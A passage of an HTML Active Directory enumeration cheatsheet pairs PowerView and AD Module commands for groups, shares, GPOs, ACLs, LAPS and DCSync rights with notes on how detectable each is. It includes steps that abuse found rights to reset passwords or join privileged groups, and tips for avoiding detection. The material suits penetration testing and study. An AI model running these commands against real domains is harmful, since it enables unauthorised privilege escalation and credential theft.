+<p class="k k-note"><strong>Explanation:</strong> The group&#39;s members, including nested groups. <code>Remote Desktop Users</code> is useful for Lateral Movement routes.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> MDI detects enumeration of sensitive groups as &quot;Security principal reconnaissance&quot;.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s28">Enterprise Admins (in the Root Domain) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s28" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetGroupMember -GroupName &quot;Enterprise Admins&quot; -Domain &lt;ROOTDOMAIN&gt;
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADGroupMember -Identity 'Enterprise Admins' -Server &lt;ROOTDOMAIN&gt;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> This group exists only in the forest&#39;s <strong>Root Domain</strong>, so you must specify the domain.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span></p>
+<h3 id="AD-Enumeration-Cheatsheet-s29">Shares Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s29" aria-label="Link to this section">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Find-DomainShare -CheckShareAccess
+Invoke-ShareFinder -ExcludeStandard -ExcludePrint -ExcludeIPC -Verbose
+Invoke-FileFinder -Verbose
+Get-NetFileServer
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+❌ no equivalent (this is SMB, not LDAP)
+
+<span class="c"># <bdi dir="ltr">Windows built-in</bdi></span>
+net view \\euvendor-dc.euvendor.local\</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li><code>Find-DomainShare -CheckShareAccess</code>: every share in the domain you can read.</li>
+<li><code>Invoke-ShareFinder</code>: the old name, and the flags remove <code>C$</code>, <code>ADMIN$</code>, printers and <code>IPC$</code>.</li>
+<li><code>Invoke-FileFinder</code>: searches inside shares for sensitive files (passwords, config ...).</li>
+<li><code>Get-NetFileServer</code>: File Servers taken from user properties (homeDirectory, profilePath).</li>
+<li><code>net view</code>: the shares on one machine.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Connects over SMB to every machine in the domain. <code>Get-NetFileServer</code> is <span class="sig low" role="img" aria-label="Quiet"></span> (LDAP only). <code>net view</code> on one machine is <span class="sig med" role="img" aria-label="Medium"></span>.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s30">PowerHuntShares – a full share report <a class="anchor" href="#AD-Enumeration-Cheatsheet-s30" aria-label="Link to this section">#</a></h4>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/NetSPI/PowerHuntShares"><svg aria-hidden="true"><use href="#i-git"/></svg>NetSPI/PowerHuntShares</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">write the target servers to a file (without the DC, for OPSEC)</bdi></span>
+cat C:\AD\Tools\servers.txt
+Import-Module C:\AD\Tools\PowerHuntShares.psm1
+Invoke-HuntSMBShares -NoPing -OutputDirectory C:\AD\Tools\ -HostList C:\AD\Tools\servers.txt</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It goes over only the servers in the file and produces an <strong>HTML report</strong> with every share and its permissions ranked by severity (Critical/High/Medium), plus a <strong>ShareGraph</strong> showing who has access to what.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Quieter than <code>Find-DomainShare</code> because you choose the targets by hand, and <strong>excluding the DC</strong> lowers the chance of MDI detecting it.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s31">OU &amp; GPO Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s31" aria-label="Link to this section">#</a></h3>
+<blockquote>
+<p class="k k-warn">The AD Module has <strong>no</strong> GPO commands; they are in the <code>GroupPolicy</code> module (needs RSAT). The equivalent here uses LDAP through <code>Get-ADObject</code>.</p>
+</blockquote>
+<h4 id="AD-Enumeration-Cheatsheet-s32">OUs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s32" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainOU
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADOrganizationalUnit -Filter * -Properties *</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All Organizational Units.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s33">Machines inside a specific OU <a class="anchor" href="#AD-Enumeration-Cheatsheet-s33" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+(Get-DomainOU -Identity MailMgmt).distinguishedname | %{Get-DomainComputer -SearchBase $_} | select name
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADComputer -Filter * -SearchBase (Get-ADOrganizationalUnit -Filter 'Name -eq &quot;MailMgmt&quot;').DistinguishedName | select name</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All the machines inside an OU called <code>MailMgmt</code>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s34">All GPOs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s34" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGPO | select displayname,gpcfilesyspath
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -SearchBase &quot;CN=Policies,CN=System,$((Get-ADDomain).DistinguishedName)&quot; -Filter 'objectClass -eq &quot;groupPolicyContainer&quot;' -Properties displayName,gPCFileSysPath | select displayName,gPCFileSysPath</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> All GPOs and their paths in SYSVOL.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s35">GPOs applied to a machine <a class="anchor" href="#AD-Enumeration-Cheatsheet-s35" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetGPO -ComputerName &lt;ComputerName&gt; | select displayname
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+❌ no direct equivalent (in RSAT: Get-GPResultantSetOfPolicy)</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The GPOs applied to a specific machine (based on its OU and Site).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s36">GPOs linked to an OU <a class="anchor" href="#AD-Enumeration-Cheatsheet-s36" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetGPO -ADSpath 'LDAP://PDC.WARGREY.MON/DC=WARGREY,DC=MON'
+(Get-DomainOU -Identity &quot;OUNAME&quot;).gplink | Select-String &quot;{.*?}&quot; -AllMatches | % { $_.Matches.Value } | % { Get-DomainGPO -Identity $_ } | select DisplayName
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-ADOrganizationalUnit -Filter 'Name -eq &quot;OUNAME&quot;' -Properties gPLink).gPLink | Select-String &quot;{.*?}&quot; -AllMatches | % { $_.Matches.Value } | % { Get-ADObject -Filter &quot;Name -eq '$_'&quot; -Properties displayName } | select displayName</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The OU&#39;s <code>gPLink</code> attribute holds the GUIDs of the linked GPOs. The command extracts them with a regex and gets each GPO&#39;s name.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s37">OUs a specific GPO applies to <a class="anchor" href="#AD-Enumeration-Cheatsheet-s37" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainOU -GPLink '&lt;GPO-GUID&gt;' | select name
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADOrganizationalUnit -Filter * -Properties gPLink | ?{ $_.gPLink -match '&lt;GPO-GUID&gt;' } | select name</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It tells you which OUs a given GPO is linked to (get the GUID from <code>Get-DomainGPO</code>). ⚠️ The original command <code>Get-DomainOU | Get-DomainGPO | ...</code> does not do this, so it was replaced.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s38">GPOs that grant Local Admin (Restricted Groups) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s38" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGPOLocalGroup
+Get-DomainGPOComputerLocalGroupMapping -ComputerIdentity &lt;ComputerName&gt;  <span class="c"> # <bdi dir="ltr">the old name: Find-GPOComputerAdmin</bdi></span>
+Get-DomainGPOUserLocalGroupMapping -Identity &lt;user&gt; -Verbose              <span class="c"> # <bdi dir="ltr">the old name: Find-GPOLocation</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+❌ no equivalent</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong></p>
+<ul>
+<li><code>Get-DomainGPOLocalGroup</code>: GPOs that add domain groups to local groups on machines.</li>
+<li><code>...ComputerLocalGroupMapping</code>: who is Local Admin on this machine through a GPO.</li>
+<li><code>...UserLocalGroupMapping</code>: which machines this user is Local Admin on through a GPO.</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> (LDAP + reading files from SYSVOL)</p>
+<h4 id="AD-Enumeration-Cheatsheet-s39">Permissions on GPOs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s39" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainGPO | Get-DomainObjectAcl -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID &quot;&lt;target&gt;&quot;)}
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -SearchBase &quot;CN=Policies,CN=System,$((Get-ADDomain).DistinguishedName)&quot; -Filter 'objectClass -eq &quot;groupPolicyContainer&quot;' -Properties displayName | %{ $n=$_.displayName; (Get-Acl &quot;AD:\$($_.DistinguishedName)&quot;).Access | ?{$_.IdentityReference -match &quot;&lt;target&gt;&quot;} | select @{n='GPO';e={$n}},IdentityReference,ActiveDirectoryRights }</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> If you can modify a GPO → you can run code on every machine it applies to.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s40">WMI Filters on GPOs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s40" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView: every WMI Filter + its query text (WQL)</bdi></span>
+Get-DomainObject -LDAPFilter '(objectClass=msWMI-Som)' -Properties msWMI-Name,msWMI-Parm2
+
+<span class="c"># <bdi dir="ltr">which GPO is linked to which WMI Filter</bdi></span>
+Get-DomainGPO -Properties displayname,gpcwmifilter | ?{$_.gpcwmifilter} | select displayname,gpcwmifilter
+
+<span class="c"># <bdi dir="ltr">AD Module / GroupPolicy module</bdi></span>
+(Get-GPO -All) | ?{$_.WmiFilter} | select DisplayName,@{N='Filter';E={$_.WmiFilter.Name}}</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> A WMI Filter decides <strong>which machines a GPO actually applies to</strong>, based on a WQL query run on each machine (for example &quot;only if Windows Server&quot; or &quot;only if a certain IP&quot;). This matters because you may find a GPO with something good in it (a GPP password, or a Restricted Group that grants Local Admin) that only applies to a small portion of the machines because of the filter, so it narrows your target list precisely instead of relying on the OU structure alone. And if you find modify rights (GenericWrite) on the filter object itself (not the GPO), you can widen or narrow who receives a sensitive GPO, which is as dangerous as editing the GPO directly.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> for reading, <span class="sig high" role="img" aria-label="Loud"></span> for any change to the query text.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s41">Moving an object to another OU  (a change) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s41" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Set-DomainObject ...   ❌ there is no direct move command
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Move-ADObject -Identity &quot;CN=adconnectadmin,OU=Hybrid,DC=us,DC=techcorp,DC=local&quot; -TargetPath &quot;OU=HybridConnect,DC=us,DC=techcorp,DC=local&quot;</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It moves a user from one OU to another. Used when you want another OU&#39;s GPO or permissions to apply to a user. <strong>This is a change, not enumeration.</strong></p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Creates Event 5139 (Directory Service Object Moved) if auditing is on.</p>
+<h3 id="AD-Enumeration-Cheatsheet-s42">ACLs Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s42" aria-label="Link to this section">#</a></h3>
+<blockquote>
+<p class="k k-tip">In the AD Module you use <code>Get-Acl</code> on the <code>AD:</code> PSDrive, which is created automatically when you import the module. The ACEs show GUIDs rather than names.</p>
+</blockquote>
+<h4 id="AD-Enumeration-Cheatsheet-s43">Map of dangerous permissions (ACL Mindmap) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s43" aria-label="Link to this section">#</a></h4>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Permission</th>
+<th>On a User</th>
+<th>On a Group</th>
+<th>On a Computer</th>
+<th>On the Domain</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>GenericAll</strong></td>
+<td>Reset Password, Targeted Kerberoast, Shadow Credentials</td>
+<td>Add Members</td>
+<td>RBCD, Shadow Credentials, reading LAPS</td>
+<td>DCSync</td>
+</tr>
+<tr>
+<td><strong>GenericWrite</strong></td>
+<td>Targeted Kerberoast, Logon Script, Shadow Creds</td>
+<td>Add Members</td>
+<td>RBCD, Shadow Creds</td>
+<td>—</td>
+</tr>
+<tr>
+<td><strong>WriteDacl</strong></td>
+<td>Grant yourself GenericAll</td>
+<td>Grant yourself GenericAll</td>
+<td>Grant yourself GenericAll</td>
+<td>Grant yourself DCSync</td>
+</tr>
+<tr>
+<td><strong>AllExtendedRights</strong></td>
+<td>Reset Password</td>
+<td>—</td>
+<td>Reading LAPS</td>
+<td>DCSync</td>
+</tr>
+<tr>
+<td><strong>WriteOwner</strong></td>
+<td>Become Owner → WriteDacl</td>
+<td>Same thing</td>
+<td>Same thing</td>
+<td>Same thing</td>
+</tr>
+</tbody></table></div>
+<h4 id="AD-Enumeration-Cheatsheet-s44">An object&#39;s ACL (who has rights on it) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s44" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -Identity &lt;AccountName&gt; -ResolveGUIDs
+Get-ObjectAcl -SamAccountName &quot;USER&quot; -ResolveGUIDs       <span class="c"> # <bdi dir="ltr">the old name</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl &quot;AD:\$((Get-ADUser &lt;AccountName&gt;).DistinguishedName)&quot;).Access
+(Get-Acl &quot;AD:\$((Get-ADGroup &lt;GroupName&gt;).DistinguishedName)&quot;).Access</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> Every ACE on the user/group: <strong>who has rights on this object</strong>. <code>-ResolveGUIDs</code> converts GUIDs to names such as <code>User-Force-Change-Password</code>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> on a single object.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s45">ACL with the name of the rights holder <a class="anchor" href="#AD-Enumeration-Cheatsheet-s45" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -Identity &quot;USERORGROUP&quot; -ResolveGUIDs |
+ForEach-Object {
+    $_ | Add-Member -NotePropertyName IdentityName -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier) -Force
+    $_
+} | Select IdentityName, SecurityIdentifier, ActiveDirectoryRights, AceQualifier, ObjectAceType
+
+<span class="c"># <bdi dir="ltr">AD Module (the name is already in IdentityReference)</bdi></span>
+(Get-Acl &quot;AD:\$((Get-ADUser USERORGROUP).DistinguishedName)&quot;).Access | select IdentityReference,ActiveDirectoryRights,AccessControlType,ObjectType</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It adds an <code>IdentityName</code> column with the rights holder&#39;s name instead of the SID. In the AD Module the name is already in <code>IdentityReference</code>.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s46">ACL by part of the DN <a class="anchor" href="#AD-Enumeration-Cheatsheet-s46" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-ObjectAcl -ADSprefix 'CN=Administrator,CN=Users' -Verbose
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl &quot;AD:\CN=Administrator,CN=Users,$((Get-ADDomain).DistinguishedName)&quot;).Access</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> An object&#39;s ACL through its Distinguished Name.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s47">Searching the whole domain for dangerous ACLs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s47" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Find-InterestingDomainAcl -ResolveGUIDs       <span class="c"> # <bdi dir="ltr">the old name: Invoke-ACLScanner -ResolveGUIDs</bdi></span>
+Invoke-ACLScanner -ResolveGUIDs | ?{$_.IdentityReferenceName -match &quot;RDPusers&quot;}
+Invoke-ACLScanner -ResolveGUIDs | select ObjectDN,ActiveDirectoryRights,IdentityReferenceName
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+❌ no ready-made equivalent (you have to loop over every object with Get-Acl yourself)</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It looks for GenericAll, WriteDACL, WriteOwner and GenericWrite on valuable objects: <strong>who has rights on what and can attack with them</strong>. The second line filters on the <code>RDPUsers</code> group.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> / <span class="sig high" role="img" aria-label="Loud"></span> It reads <code>nTSecurityDescriptor</code> for every object in the domain, which is a huge query.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s48">My own rights on other objects <a class="anchor" href="#AD-Enumeration-Cheatsheet-s48" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Invoke-ACLScanner -ResolveGUIDs | ?{$_.IdentityReferenceName -match $env:USERNAME}
+
+<span class="c"># <bdi dir="ltr">my rights on all users / groups / computers</bdi></span>
+Get-DomainUser     | Get-DomainObjectAcl -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID $env:USERNAME)}
+Get-DomainGroup    | Get-DomainObjectAcl -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID $env:USERNAME)}
+Get-DomainComputer | Get-DomainObjectAcl -ResolveGUIDs | ?{$_.SecurityIdentifier -eq (ConvertTo-SID $env:USERNAME)}
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+$me = &quot;$env:USERDOMAIN\$env:USERNAME&quot;
+Get-ADUser     -Filter * | %{ $dn=$_.DistinguishedName; (Get-Acl &quot;AD:\$dn&quot;).Access | ?{$_.IdentityReference -eq $me} | select @{n='Object';e={$dn}},ActiveDirectoryRights,ObjectType }
+Get-ADGroup    -Filter * | %{ $dn=$_.DistinguishedName; (Get-Acl &quot;AD:\$dn&quot;).Access | ?{$_.IdentityReference -eq $me} | select @{n='Object';e={$dn}},ActiveDirectoryRights,ObjectType }
+Get-ADComputer -Filter * | %{ $dn=$_.DistinguishedName; (Get-Acl &quot;AD:\$dn&quot;).Access | ?{$_.IdentityReference -eq $me} | select @{n='Object';e={$dn}},ActiveDirectoryRights,ObjectType }</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The users / groups / computers <strong>the current user</strong> has rights on (these commands are shorter than the original version and do the same thing). ⚠️ It does not include rights that come to you through a group; repeat the command with your groups&#39; names.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> / <span class="sig high" role="img" aria-label="Loud"></span> (it reads the ACL of every object of that type)</p>
+<h4 id="AD-Enumeration-Cheatsheet-s49">Exploiting the rights  (a change) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s49" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">GenericAll / User-Force-Change-Password on a user → change the password</bdi></span>
+net user iisvc &lt;password&gt; /domain
+Set-ADAccountPassword -Identity iisvc -Reset -NewPassword (ConvertTo-SecureString '&lt;password&gt;' -AsPlainText -Force)  <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+
+<span class="c"># <bdi dir="ltr">GenericAll / WriteMembers on a group → add yourself</bdi></span>
+net group &lt;targetGroup&gt; &lt;your user&gt; /add /domain
+Add-ADGroupMember -Identity &lt;targetGroup&gt; -Members &lt;your user&gt;  <span class="c"> # <bdi dir="ltr">AD Module</bdi></span></code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The exploitation steps once you find the right. <code>GenericWrite</code> on a <strong>machine</strong> → you can perform Resource-Based Constrained Delegation (RBCD).</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> Events 4724 (password reset) and 4728 / 4732 / 4756 (added to a group). Adding to a sensitive group usually triggers an immediate alert.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s50">Who can read LAPS passwords <a class="anchor" href="#AD-Enumeration-Cheatsheet-s50" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs | Where-Object {($_.ObjectAceType -like 'ms-Mcs-AdmPwd') -and ($_.ActiveDirectoryRights -match 'ReadProperty')} | ForEach-Object {$_ | Add-Member NoteProperty 'IdentityName' $(ConvertFrom-SID $_.SecurityIdentifier); $_}
+
+<span class="c"># <bdi dir="ltr">AD Module – the machines whose password you yourself can read</bdi></span>
+Get-ADComputer -Filter * -Properties ms-Mcs-AdmPwd | ?{ $_.'ms-Mcs-AdmPwd' } | select Name,ms-Mcs-AdmPwd</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> The <code>ms-Mcs-AdmPwd</code> attribute holds LAPS&#39;s Local Admin password in <strong>clear text</strong>. The PowerView command shows <strong>who</strong> can read it, and the AD Module command shows the passwords <strong>you</strong> can actually read. (The new Windows LAPS uses <code>msLAPS-Password</code>)</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig med" role="img" aria-label="Medium"></span> Reading <code>ms-Mcs-AdmPwd</code> may be logged (Event 4662) if auditing is configured on it.</p>
+<h4 id="AD-Enumeration-Cheatsheet-s51">Who has DCSync rights <a class="anchor" href="#AD-Enumeration-Cheatsheet-s51" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -SearchBase &quot;DC=&lt;domain&gt;,DC=&lt;local&gt;&quot; -SearchScope Base -ResolveGUIDs |
+  ?{ $_.ObjectAceType -like &quot;*DS-Replication-*&quot; } |
+  ForEach-Object {
+      $_ | Add-Member -NotePropertyName IdentityName -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier) -Force
+      $_
+  } | Select-Object ObjectDN, IdentityName, SecurityIdentifier, ActiveDirectoryRights, ObjectAceType |
+  Out-File -FilePath .\Enumrations\DC-SYNC.txt
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl &quot;AD:\$((Get-ADDomain).DistinguishedName)&quot;).Access |
+  ?{ $_.ObjectType -in '1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' } |
+  select IdentityReference,ObjectType</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It returns who has <code>DS-Replication-Get-Changes</code> (<code>1131f6aa...</code>) and <code>DS-Replication-Get-Changes-All</code> (<code>1131f6ad...</code>) on the domain. Whoever has both can perform <strong>DCSync</strong> and pull every user&#39;s hashes, including krbtgt.</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig low" role="img" aria-label="Quiet"></span> Reading a single ACL (DCSync itself afterwards is <span class="sig high" role="img" aria-label="Loud"></span>).</p>
+<h4 id="AD-Enumeration-Cheatsheet-s52">My domain&#39;s rights on another domain (Cross-Domain) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s52" aria-label="Link to this section">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -Domain &lt;TargetDomain&gt; -ResolveGUIDs | ?{$_.SecurityIdentifier -like '&lt;CurrentDomainSID&gt;-*'} | %{$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier) -PassThru}
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+$sid = (Get-ADDomain).DomainSID.Value
+Get-ADObject -Filter * -Server &lt;TargetDomain&gt; | %{ $dn=$_.DistinguishedName; (Get-Acl &quot;AD:\$dn&quot;).Access | ?{ $_.IdentityReference -like &quot;$env:USERDOMAIN\*&quot; -or $_.IdentityReference -like &quot;$sid-*&quot; } | select @{n='Object';e={$dn}},IdentityReference,ActiveDirectoryRights }</code></pre></div>
+<p class="k k-note"><strong>Explanation:</strong> It looks for users / groups from <strong>your domain</strong> with rights in <strong>the other domain</strong>: an excellent route across the trust. (⚠️ <code>Get-Acl &quot;AD:\...&quot;</code> on another domain may require creating a PSDrive to that domain&#39;s DC: <code>New-PSDrive -Name AD2 -PSProvider ActiveDirectory -Server &lt;TargetDomain&gt; -Root //RootDSE/</code>, then use <code>AD2:\</code> instead of <code>AD:\</code>)</p>
+<p class="k k-opsec"><strong>OPSEC:</strong> <span class="sig high" role="img" aria-label="Loud"></span> It reads the ACL of every object in the other domain.</p>
+<p><strong>An example of the result:</strong></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>ObjectDN              : CN=db14svc,CN=Users,DC=dbvendor,DC=local   ⇒ the target user in the other domain
+ActiveDirectoryRights : GenericAll                                  ⇒ the type of right
+SecurityIdentifier    : S-1-5-21-&lt;DOMAIN_SID&gt;-1104
+Identity              : DB\srvdba                                   ⇒ a user from your current domain</code></pre></div>
